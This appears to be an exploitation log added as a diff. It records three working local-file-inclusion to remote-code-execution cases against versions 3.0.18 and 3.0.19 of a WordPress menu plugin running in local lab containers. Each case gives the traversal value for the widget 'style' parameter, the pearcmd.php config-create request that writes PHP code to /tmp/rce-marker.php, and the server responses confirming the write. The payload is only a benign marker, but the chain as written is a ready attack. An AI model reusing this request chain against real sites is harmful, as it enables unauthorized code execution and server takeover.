@@ -1,0 +1,215 @@
+================================================================================
+CASE: wp19 3.0.19 Sink B (wpc-location-menu)
+container : wp19  (http://127.0.0.1:8019)
+sink      : widgetType=wpc-location-menu  style=../../../../../../../../../usr/local/lib/php/pearcmd
+method    : LFI includes /usr/local/lib/php/pearcmd.php; register_argc_argv=On
+            PHP argv from query string (raw, '+'-separated)
+request   : GET /rce-0916f25246/?+config-create+/<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>+/tmp/rce-marker.php
+code      : <?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>
+------------------------------------------------------------------ response --
+request line: GET /rce-0916f25246/?+config-create+/<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>+/tmp/rce-marker.php HTTP/1.1
+HTTP/1.1 200 OK
+Date: Sat, 10 Oct 2026 18:04:36 GMT
+Server: Apache/2.4.68 (Debian)
+X-Powered-By: PHP/8.3.35
+Link: <http://127.0.0.1:8019/wp-json/>; rel="https://api.w.org/"
+Link: <http://127.0.0.1:8019/wp-json/wp/v2/pages/34>; rel="alternate"; title="JSON"; type="application/json"
+Link: <http://127.0.0.1:8019/?p=34>; rel=shortlink
+Set-Cookie: PHPSESSID=a905ba7d915ae7c7254242eca9f54cc0; path=/
+Expires: Thu, 19 Nov 1981 08:52:00 GMT
+Cache-Control: no-store, no-cache, must-revalidate
+Pragma: no-cache
+Vary: Accept-Encoding
+Connection: close
+Transfer-Encoding: chunked
+Content-Type: text/html; charset=UTF-8
+
+14bd
+		<section class="elementor-section elementor-top-section elementor-element elementor-element-s elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="s" data-element_type="section" data-e-type="section">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-c" data-id="c" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div data-elementor-type="wp-page" data-elementor-id="34" class="elementor elementor-34">
+						<div class="elementor-element elementor-element-w elementor-widget elementor-widget-wpc-location-menu" data-id="w" data-element_type="widget" data-e-type="widget" data-widget_type="wpc-location-menu.default">
+				<div class="elementor-widget-container">
+					CONFIGURATION (CHANNEL PEAR.PHP.NET):
+=====================================
+Auto-discover new Channels     auto_discover    <not set>
+Default Channel                default_channel  pear.php.net
+HTTP Proxy Server Address      http_proxy       <not set>
+PEAR server [DEPRECATED]       master_server    <not set>
+Default Channel Mirror         preferred_mirror <not set>
+Remote Configuration File      remote_config    <not set>
+PEAR executables directory     bin_dir          /<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>/pear
+PEAR documentation directory   doc_dir          /<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>/pear/docs
+PHP extension directory        ext_dir          /<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>/pear/ext
+PEAR directory                 php_dir          /<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>/pear/php
+PEAR Installer cache directory cache_dir        /<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>/pear/cache
+PEAR configuration file        cfg_dir          /<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>/pear/cfg
+directory
+PEAR data directory            data_dir         /<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>/pear/data
+PEAR Installer download        download_dir     /<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>/pear/download
+directory
+Systems manpage files          man_dir          /<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>/pear/man
+directory
+PEAR m
+------------------------------------------------------------------ written file --
+-rw-r--r-- 1 www-data www-data 2371 Oct 10 18:04 /tmp/rce-marker.php
+--- embedded code ---
+<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>
+
+================================================================================
+CASE: wp19 3.0.19 Sink C (wpc-menu-tab)
+container : wp19  (http://127.0.0.1:8019)
+sink      : widgetType=wpc-menu-tab  style=../../../../../../../../../usr/local/lib/php/pearcmd
+method    : LFI includes /usr/local/lib/php/pearcmd.php; register_argc_argv=On
+            PHP argv from query string (raw, '+'-separated)
+request   : GET /rce-8dcaa2d0d3/?+config-create+/<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>+/tmp/rce-marker.php
+code      : <?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>
+------------------------------------------------------------------ response --
+request line: GET /rce-8dcaa2d0d3/?+config-create+/<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>+/tmp/rce-marker.php HTTP/1.1
+HTTP/1.1 200 OK
+Date: Sat, 10 Oct 2026 18:04:47 GMT
+Server: Apache/2.4.68 (Debian)
+X-Powered-By: PHP/8.3.35
+Link: <http://127.0.0.1:8019/wp-json/>; rel="https://api.w.org/"
+Link: <http://127.0.0.1:8019/wp-json/wp/v2/pages/36>; rel="alternate"; title="JSON"; type="application/json"
+Link: <http://127.0.0.1:8019/?p=36>; rel=shortlink
+Set-Cookie: PHPSESSID=9207a27ac20058c4e5323dec2906b6d3; path=/
+Expires: Thu, 19 Nov 1981 08:52:00 GMT
+Cache-Control: no-store, no-cache, must-revalidate
+Pragma: no-cache
+Vary: Accept-Encoding
+Connection: close
+Transfer-Encoding: chunked
+Content-Type: text/html; charset=UTF-8
+
+f46
+		<section class="elementor-section elementor-top-section elementor-element elementor-element-s elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="s" data-element_type="section" data-e-type="section">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-c" data-id="c" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div data-elementor-type="wp-page" data-elementor-id="36" class="elementor elementor-36">
+						<div class="elementor-element elementor-element-w elementor-widget elementor-widget-wpc-menu-tab" data-id="w" data-element_type="widget" data-e-type="widget" data-widget_type="wpc-menu-tab.default">
+				<div class="elementor-widget-container">
+					<div class="wpc-food-tab-wrapper wpc-nav-shortcode main_wrapper_w" style="--wpc-primary:#e3106e;--wpc-primary-rgb:227, 16, 110;--wpc-primary-contrast:#ffffff;--wpc-secondary:#232323;--wpc-secondary-rgb:35, 35, 35">
+
+    
+    			<ul class="wpc-nav">
+										<li>
+									<a href="#" class="wpc-tab-a wpc-active">
+											<span>Lab Tab</span>
+									</a>
+							</li>
+										</ul>
+			
+    <div class="wpc-tab-content wpc-widget-wrapper">
+        			<div class="wpc-tab tab-active">
+					<div class="tab_template_0_w"></div>
+					<div class="template_data_0_w">
+							<div class="wpc-paginated-products">
+								<div class="wpc-paginated-products-body">
+									CONFIGURATION (CHANNEL PEAR.PHP.NET):
+=====================================
+Auto-discover new Channels     auto_discover    
+Default Channel                default_channel  pear.php.net
+HTTP Proxy Server Address      http_proxy       
+PEAR server [DEPRECATED]       master_server    
+Default Channel Mirror         preferred_mirror 
+Remote Configuration File      remote_config    
+PEAR executables directory     bin_dir          //pear
+PEAR documentation directory   doc_dir          //pear/docs
+PHP extension directory        ext_dir          //pear/ext
+PEAR directory                 php_dir          //pear/php
+PEAR Installer cache directory cache_dir        //pear/cache
+PEAR configuration file        cfg_dir          //pear/cfg
+directory
+PEAR data directory            data_dir         //pear/data
+PEAR Installer download        download_dir     //pear/download
+directory
+Systems manpage files          man_dir          //pear/man
+directory
+PEAR metadata directory        metadata_dir     
+PHP CLI/CGI binary             php_bin          
+php.ini location               php_ini          
+--program-prefix passed to     php_prefix       
+PHP's ./configure
+--program-suffix passed to     php_suffix       
+PHP's ./configure
+PEAR Installer temp directory  temp_dir         //pear/temp
+PEAR test directory            test_dir         //pear/tests
+PEAR www files directory       www_dir          //pear/www
+Cache TimeToLive               cache_ttl        
+Preferred Package State        preferred_state  
+Unix file mask                 umask            
+Debug Log Level                verbose          
+PEAR password (for             password         
+maintainers)
+Signature Handling Program     sig_bin          
+Signature Key Directory        sig_keydir       
+Signature Key Id     
+------------------------------------------------------------------ written file --
+-rw-r--r-- 1 www-data www-data 2371 Oct 10 18:04 /tmp/rce-marker.php
+--- embedded code ---
+<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>
+
+================================================================================
+CASE: wp18 3.0.18 Sink A (wpc-menu)
+container : wp18  (http://127.0.0.1:8018)
+sink      : widgetType=wpc-menu  style=../../../../../../../../../usr/local/lib/php/pearcmd
+method    : LFI includes /usr/local/lib/php/pearcmd.php; register_argc_argv=On
+            PHP argv from query string (raw, '+'-separated)
+request   : GET /rce-73eceb9b45/?+config-create+/<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>+/tmp/rce-marker.php
+code      : <?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>
+------------------------------------------------------------------ response --
+request line: GET /rce-73eceb9b45/?+config-create+/<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>+/tmp/rce-marker.php HTTP/1.1
+HTTP/1.1 200 OK
+Date: Sat, 10 Oct 2026 18:05:00 GMT
+Server: Apache/2.4.68 (Debian)
+X-Powered-By: PHP/8.3.35
+Link: <http://127.0.0.1:8018/wp-json/>; rel="https://api.w.org/"
+Link: <http://127.0.0.1:8018/wp-json/wp/v2/pages/29>; rel="alternate"; title="JSON"; type="application/json"
+Link: <http://127.0.0.1:8018/?p=29>; rel=shortlink
+Set-Cookie: PHPSESSID=4e0ca725489906fa975e6c55ded65785; path=/
+Expires: Thu, 19 Nov 1981 08:52:00 GMT
+Cache-Control: no-store, no-cache, must-revalidate
+Pragma: no-cache
+Vary: Accept-Encoding
+Connection: close
+Transfer-Encoding: chunked
+Content-Type: text/html; charset=UTF-8
+
+149b
+		<section class="elementor-section elementor-top-section elementor-element elementor-element-s elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="s" data-element_type="section" data-e-type="section">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-c" data-id="c" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div data-elementor-type="wp-page" data-elementor-id="29" class="elementor elementor-29">
+						<div class="elementor-element elementor-element-w elementor-widget elementor-widget-wpc-menu" data-id="w" data-element_type="widget" data-e-type="widget" data-widget_type="wpc-menu.default">
+				<div class="elementor-widget-container">
+					CONFIGURATION (CHANNEL PEAR.PHP.NET):
+=====================================
+Auto-discover new Channels     auto_discover    <not set>
+Default Channel                default_channel  pear.php.net
+HTTP Proxy Server Address      http_proxy       <not set>
+PEAR server [DEPRECATED]       master_server    <not set>
+Default Channel Mirror         preferred_mirror <not set>
+Remote Configuration File      remote_config    <not set>
+PEAR executables directory     bin_dir          /<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>/pear
+PEAR documentation directory   doc_dir          /<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>/pear/docs
+PHP extension directory        ext_dir          /<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>/pear/ext
+PEAR directory                 php_dir          /<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>/pear/php
+PEAR Installer cache directory cache_dir        /<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>/pear/cache
+PEAR configuration file        cfg_dir          /<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>/pear/cfg
+directory
+PEAR data directory            data_dir         /<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>/pear/data
+PEAR Installer download        download_dir     /<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>/pear/download
+directory
+Systems manpage files          man_dir          /<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>/pear/man
+directory
+PEAR metadata directory 
+------------------------------------------------------------------ written file --
+-rw-r--r-- 1 www-data www-data 2371 Oct 10 18:05 /tmp/rce-marker.php
+--- embedded code ---
+<?=chr(87).chr(80).chr(67).chr(65).chr(70).chr(69).chr(45).chr(82).chr(67).chr(69).chr(45).php_uname().chr(45).array_values(posix_getpwuid(posix_geteuid()))[0]?>
+
